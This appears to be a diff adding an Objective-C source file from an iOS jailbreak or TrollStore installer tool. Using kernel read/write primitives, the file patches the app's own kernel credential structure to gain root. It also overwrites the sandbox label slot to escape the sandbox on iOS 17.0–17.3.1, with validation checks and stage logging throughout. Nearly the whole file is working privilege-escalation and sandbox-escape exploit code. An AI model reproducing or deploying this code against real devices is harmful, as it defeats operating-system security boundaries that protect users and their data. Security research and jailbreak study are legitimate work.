@@ -1,0 +1,379 @@
+#import "PEBypass.h"
+#import "TIDLogger.h"
+#import "TIDRecovery.h"
+
+#import <UIKit/UIDevice.h>
+#include <sys/param.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <fcntl.h>
+
+// libproc.h is absent from the bundled iPhoneOS16.5 SDK, but these
+// libSystem functions are present at runtime.
+#ifndef PROC_ALL_PIDS
+#define PROC_ALL_PIDS 1
+#endif
+int proc_listpids(uint32_t type, uint32_t typeinfo, void *buffer, int buffersize) __attribute__((weak_import));
+int proc_pidpath(int pid, void *buffer, uint32_t buffersize) __attribute__((weak_import));
+int csops(pid_t pid, unsigned int ops, void *useraddr, size_t usersize) __attribute__((weak_import));
+
+#include "Lara/utils.h"
+#include "Lara/darksword.h"
+#include "Lara/offsets.h"
+
+extern uint64_t VM_MIN_KERNEL_ADDRESS;
+extern uint64_t VM_MAX_KERNEL_ADDRESS;
+uint64_t sbx_ucredbyproc(uint64_t proc);
+
+// Dopamine ucred layout (BaseBin/libjailbreak/src/info.c).
+#define TID_UCRED_UID    0x18
+#define TID_UCRED_RUID   0x1C
+#define TID_UCRED_SVUID  0x20
+#define TID_UCRED_GROUPS 0x28
+#define TID_UCRED_RGID   0x68
+#define TID_UCRED_SVGID  0x6C
+#define TID_UCRED_LABEL  0x78
+
+// Dopamine proc_ro layout for iOS 15.2+.
+#define TID_PROC_RO_CSFLAGS 0x1C
+
+#define TID_LABEL_SANDBOX_SLOT 0x10
+#define TID_CS_PLATFORM_BINARY 0x04000000
+#define TID_CS_OPS_STATUS      0x0
+
+static NSString *const kTIDPEVersion = @"SAFE-PE-v6";
+
+static void TIDPELog(NSString *format, ...)
+{
+	va_list arguments;
+	va_start(arguments, format);
+	NSString *message = [[NSString alloc] initWithFormat:format arguments:arguments];
+	va_end(arguments);
+	[[TIDLogger sharedLogger] log:[NSString stringWithFormat:@"[pe] %@", message]];
+	if ([message rangeOfString:@"refusing"].location != NSNotFound ||
+	    [message rangeOfString:@"failed"].location != NSNotFound ||
+	    [message rangeOfString:@"aborted"].location != NSNotFound ||
+	    [message rangeOfString:@"invalid"].location != NSNotFound ||
+	    [message rangeOfString:@"not writable"].location != NSNotFound) {
+		[[TIDRecovery shared] setError:message];
+	}
+}
+
+static void TIDFlushNow(void);
+
+// Stage markers are also visible in the on-screen log. If the device reboots,
+// the last marker the user saw tells us exactly which write caused it.
+static void TIDStage(NSString *stage)
+{
+	[[TIDLogger sharedLogger] log:[NSString stringWithFormat:@"[stage] %@", stage]];
+	// Persist the marker and upload it BEFORE the following kernel write. A
+	// panic inside ds_kwrite* then leaves both the file and the bridge with
+	// the exact stage that was about to touch the kernel.
+	[[TIDRecovery shared] setStage:stage detail:nil];
+	TIDFlushNow();
+}
+
+static void TIDFlushNow(void)
+{
+	[[TIDLogger sharedLogger] flushSync];
+}
+
+static bool TIDIsKernelPointer(uint64_t address)
+{
+	return address > VM_MIN_KERNEL_ADDRESS && address < VM_MAX_KERNEL_ADDRESS;
+}
+
+// Every write is verified against its own readback. If a single field does not
+// stick, we abort before touching anything else or installing TrollStore.
+static BOOL TIDWrite32Checked(uint64_t address, uint32_t value, const char *name)
+{
+	ds_kwrite32(address, value);
+	uint32_t actual = ds_kread32(address);
+	if (actual != value) {
+		TIDPELog(@"write failed: %s at 0x%llx wanted 0x%x got 0x%x", name,
+		         (unsigned long long)address, value, actual);
+		return NO;
+	}
+	return YES;
+}
+
+static BOOL TIDWrite64Checked(uint64_t address, uint64_t value, const char *name)
+{
+	ds_kwrite64(address, value);
+	uint64_t actual = ds_kread64(address);
+	if (actual != value) {
+		TIDPELog(@"write failed: %s at 0x%llx wanted 0x%llx got 0x%llx", name,
+		         (unsigned long long)address, (unsigned long long)value, (unsigned long long)actual);
+		return NO;
+	}
+	return YES;
+}
+
+// Lara's kwrite32 is a 32-byte read/modify/write. Doing six separate ones over
+// overlapping ucred fields means seven kernel writes with overlapping windows.
+// Instead, build one 32-byte image per region, zero only the fields we need and
+// write it once. Every other byte (including the label pointer) is preserved.
+static BOOL TIDWriteUcredBlock(uint64_t ucred, uint32_t base, const uint32_t *relativeOffsets,
+                               size_t count, const char *name)
+{
+	uint8_t image[32];
+	ds_kread(ucred + base, image, sizeof(image));
+	for (size_t i = 0; i < count; i++) {
+		*(uint32_t *)(image + relativeOffsets[i]) = 0;
+	}
+	ds_kwrite(ucred + base, image, sizeof(image));
+	for (size_t i = 0; i < count; i++) {
+		uint32_t actual = ds_kread32(ucred + base + relativeOffsets[i]);
+		if (actual != 0) {
+			TIDPELog(@"write failed: %s at 0x%x wanted 0 got 0x%x", name,
+			         base + relativeOffsets[i], actual);
+			return NO;
+		}
+	}
+	return YES;
+}
+
+uint64_t TIDFindLaunchdProc(void)
+{
+	uint64_t proc = procbyname("launchd");
+	if (TIDIsKernelPointer(proc)) {
+		TIDPELog(@"launchd resolved by name: 0x%llx", (unsigned long long)proc);
+		return proc;
+	}
+
+	// Dopamine proc_find() retries the list walk to survive concurrent changes.
+	for (int attempt = 0; attempt < 5; attempt++) {
+		proc = procbypid(1);
+		if (TIDIsKernelPointer(proc)) {
+			TIDPELog(@"launchd resolved via pid 1 fallback (attempt %d): 0x%llx", attempt + 1, (unsigned long long)proc);
+			return proc;
+		}
+	}
+
+	int count = 0;
+	proc_entry_t *list = proclist("launchd", &count);
+	if (list) {
+		for (int i = 0; i < count; i++) {
+			if (TIDIsKernelPointer(list[i].kaddr)) {
+				proc = list[i].kaddr;
+				break;
+			}
+		}
+		free_proclist(list);
+		if (TIDIsKernelPointer(proc)) {
+			TIDPELog(@"launchd resolved via proclist fallback: 0x%llx", (unsigned long long)proc);
+			return proc;
+		}
+	}
+
+	// Dopamine's userland pattern: enumerate PIDs and match /sbin/launchd.
+	int pidCount = proc_listpids(PROC_ALL_PIDS, 0, NULL, 0);
+	if (pidCount > 0) {
+		pid_t *pids = calloc((size_t)pidCount, sizeof(pid_t));
+		if (pids) {
+			int found = proc_listpids(PROC_ALL_PIDS, 0, pids, (int)(pidCount * sizeof(pid_t)));
+			for (int i = 0; i < found; i++) {
+				char path[4 * MAXPATHLEN];
+				int length = proc_pidpath(pids[i], path, sizeof(path));
+				if (length <= 0) continue;
+				if (strcmp(path, "/sbin/launchd") != 0) continue;
+				uint64_t candidate = procbypid(pids[i]);
+				if (TIDIsKernelPointer(candidate)) {
+					proc = candidate;
+					break;
+				}
+			}
+			free(pids);
+		}
+	}
+	if (TIDIsKernelPointer(proc)) {
+		TIDPELog(@"launchd resolved via /sbin/launchd path fallback: 0x%llx", (unsigned long long)proc);
+		return proc;
+	}
+
+	// Diagnostic only. We never steal launchd's ucred: that bypasses ucred
+	// refcounting and is what caused reboots.
+	TIDPELog(@"launchd lookup unavailable; continuing with direct ucred patch");
+	return 0;
+}
+
+BOOL TIDAcquireRootAndUnsandbox(void)
+{
+	// Never patch on an unsupported firmware: wrong offsets can panic the kernel.
+	BOOL supportedVersion = SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"17.0") &&
+	                        !SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"17.3.2");
+	if (!supportedVersion) {
+		TIDPELog(@"refusing to patch: iOS %@ is outside 17.0 - 17.3.1", [UIDevice currentDevice].systemVersion);
+		return NO;
+	}
+
+	// Require Lara's patchfound offsets. Never guess them for a kernel write.
+	if (!off_proc_p_proc_ro || !off_proc_ro_p_ucred || !off_ucred_cr_label ||
+	    !off_proc_p_flag || !off_proc_p_pid) {
+		TIDPELog(@"refusing to patch: kernel offsets are incomplete");
+		return NO;
+	}
+
+	TIDPELog(@"%@: two ucred block writes + one label write, no proc_ro/platformization writes", kTIDPEVersion);
+
+	// Send everything collected so far BEFORE the first kernel write. If the
+	// device reboots during the patch, the bridge still has the diagnostics.
+	TIDFlushNow();
+
+	// Diagnostic only.
+	TIDFindLaunchdProc();
+
+	uint64_t proc = ds_get_our_proc();
+	if (!TIDIsKernelPointer(proc)) proc = ourproc();
+	if (!TIDIsKernelPointer(proc)) proc = procbypid(getpid());
+	if (!TIDIsKernelPointer(proc)) {
+		TIDPELog(@"refusing to patch: failed to resolve our proc");
+		TIDFlushNow();
+		return NO;
+	}
+	if (ds_kread32(proc + off_proc_p_pid) != (uint32_t)getpid()) {
+		TIDPELog(@"refusing to patch: proc does not match our pid");
+		TIDFlushNow();
+		return NO;
+	}
+
+	// Dopamine proc_ucred() uses plain PAC-stripped pointers. SMR-decoding them
+	// can point at the wrong object on iOS 17.
+	uint64_t procRO = ds_kreadptr(proc + off_proc_p_proc_ro);
+	if (!TIDIsKernelPointer(procRO)) {
+		uint64_t smrProcRO = ds_kreadsmrptr(proc + off_proc_p_proc_ro);
+		TIDPELog(@"proc_ro plain pointer invalid; SMR candidate=0x%llx", (unsigned long long)smrProcRO);
+		if (TIDIsKernelPointer(smrProcRO)) procRO = smrProcRO;
+	}
+	if (!TIDIsKernelPointer(procRO)) {
+		TIDPELog(@"refusing to patch: invalid proc_ro");
+		TIDFlushNow();
+		return NO;
+	}
+
+	uint64_t ucred = ds_kreadptr(procRO + off_proc_ro_p_ucred);
+	uint64_t laraUcred = sbx_ucredbyproc(proc);
+	TIDPELog(@"ucred candidates: dopamine=0x%llx lara=0x%llx",
+	         (unsigned long long)ucred, (unsigned long long)laraUcred);
+	if (!TIDIsKernelPointer(ucred)) ucred = laraUcred;
+	if (!TIDIsKernelPointer(ucred)) ucred = ds_kreadsmrptr(procRO + off_proc_ro_p_ucred);
+	if (!TIDIsKernelPointer(ucred)) {
+		TIDPELog(@"refusing to patch: invalid ucred");
+		TIDFlushNow();
+		return NO;
+	}
+
+	// Strongest possible guard that we found OUR ucred: its uid must match
+	// what the kernel reports to userland before we modify it.
+	int32_t beforeUid = (int32_t)ds_kread32(ucred + TID_UCRED_UID);
+	int32_t beforeGid = (int32_t)ds_kread32(ucred + TID_UCRED_RGID);
+	int32_t userUid = (int32_t)getuid();
+	if (beforeUid <= 0 || beforeUid > 65535 || beforeUid != userUid) {
+		TIDPELog(@"refusing to patch: ucred uid %d does not match getuid() %d",
+		         (int)beforeUid, (int)userUid);
+		TIDFlushNow();
+		return NO;
+	}
+
+	uint64_t label = ds_kreadptr(ucred + TID_UCRED_LABEL);
+	if (!TIDIsKernelPointer(label)) label = ds_kreadsmrptr(ucred + TID_UCRED_LABEL);
+	if (!TIDIsKernelPointer(label)) {
+		TIDPELog(@"refusing to patch: invalid MAC label");
+		TIDFlushNow();
+		return NO;
+	}
+
+	uint64_t sandboxBefore = ds_kread64(label + TID_LABEL_SANDBOX_SLOT);
+	BOOL plausibleSandbox = TIDIsKernelPointer(sandboxBefore) ||
+	                        sandboxBefore == 0 || sandboxBefore == (uint64_t)-1;
+	if (!plausibleSandbox) {
+		TIDPELog(@"refusing to patch: implausible sandbox slot 0x%llx", (unsigned long long)sandboxBefore);
+		TIDFlushNow();
+		return NO;
+	}
+
+	TIDPELog(@"validated: proc=0x%llx proc_ro=0x%llx ucred=0x%llx label=0x%llx uid=%d gid=%d sandboxBefore=0x%llx",
+	         (unsigned long long)proc, (unsigned long long)procRO,
+	         (unsigned long long)ucred, (unsigned long long)label,
+	         (int)beforeUid, (int)beforeGid, (unsigned long long)sandboxBefore);
+	TIDPELog(@"offsets: proc_ro=0x%x pid=0x%x flag=0x%x ucred=0x%x label=0x%x",
+	         off_proc_p_proc_ro, off_proc_p_pid, off_proc_p_flag,
+	         off_proc_ro_p_ucred, off_ucred_cr_label);
+
+	// Last flush immediately before the first kernel write.
+	TIDFlushNow();
+	TIDStage(@"pe-validated-before-writes");
+	TIDInstallKernelWriteObserver();
+
+	// SAFE-PE-v5: two 32-byte ucred writes instead of six overlapping ones.
+	// Block 1 (ucred+0x18): uid, ruid, svuid, groups.
+	static const uint32_t kPosixFields[] = {
+		TID_UCRED_UID - 0x18,
+		TID_UCRED_RUID - 0x18,
+		TID_UCRED_SVUID - 0x18,
+		TID_UCRED_GROUPS - 0x18
+	};
+	TIDStage(@"writing-ucred-block1");
+	if (!TIDWriteUcredBlock(ucred, 0x18, kPosixFields,
+	                        sizeof(kPosixFields) / sizeof(kPosixFields[0]), "ucred.posix")) goto fail;
+	TIDStage(@"ucred-block1-ok");
+
+	// Block 2 (ucred+0x68): rgid and svgid. The label pointer at +0x78 is
+	// preserved byte-for-byte by the read/modify/write image.
+	static const uint32_t kGidFields[] = {
+		TID_UCRED_RGID - 0x68,
+		TID_UCRED_SVGID - 0x68
+	};
+	TIDStage(@"writing-ucred-block2");
+	if (!TIDWriteUcredBlock(ucred, 0x68, kGidFields,
+	                        sizeof(kGidFields) / sizeof(kGidFields[0]), "ucred.gids")) goto fail;
+	TIDStage(@"pe-ucred-root-ok");
+
+	// This is the unsandbox step. Lara's sbx_escape() chain patching is not
+	// performed: it rewrites sandbox extension objects and can panic iOS 17,
+	// while this single label write removes the sandbox policy outright.
+	TIDStage(@"writing-label-sandbox");
+	if (!TIDWrite64Checked(label + TID_LABEL_SANDBOX_SLOT, (uint64_t)-1, "label.sandbox")) goto fail;
+	TIDStage(@"pe-label-cleared");
+
+	// P_SUGID and the proc flag write are intentionally omitted. Dopamine's
+	// own implementation has `flag &= P_SUGID` (keeps the bit) and the flag is
+	// not needed for uid 0 or for TrollStore installation.
+
+	if (getuid() != 0 || getgid() != 0) {
+		TIDPELog(@"root verification failed: uid=%d gid=%d", getuid(), getgid());
+		goto fail;
+	}
+
+	// SAFE-PE-v5: no proc_ro.csflags / CS_PLATFORM_BINARY write. That is the
+	// only write into a protected read-only kernel structure and it happens
+	// after root, which matches the observed "reboot right after the patch".
+	// TrollStore Helper needs root and unsandbox, not platformization.
+	TIDStage(@"pe-platformization-skipped");
+
+	// Userland proof that the sandbox is really gone.
+	const char *probePath = "/var/mobile/.tid_unsandbox_probe";
+	int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+	if (fd >= 0) {
+		close(fd);
+		unlink(probePath);
+	}
+	TIDPELog(@"sandbox probe: %@", fd >= 0 ? @"writable" : @"not writable");
+	if (fd < 0) {
+		TIDPELog(@"aborting before TrollStore install: sandbox still active");
+		goto fail;
+	}
+
+	TIDStage(@"pe-done-unsandboxed");
+	TIDPELog(@"root acquired safely by direct ucred patch (uid=0 gid=0)");
+	TIDRemoveKernelWriteObserver();
+	TIDFlushNow();
+	return YES;
+
+fail:
+	TIDRemoveKernelWriteObserver();
+	TIDPELog(@"patch aborted safely; no TrollStore install attempted");
+	TIDFlushNow();
+	return NO;
+}
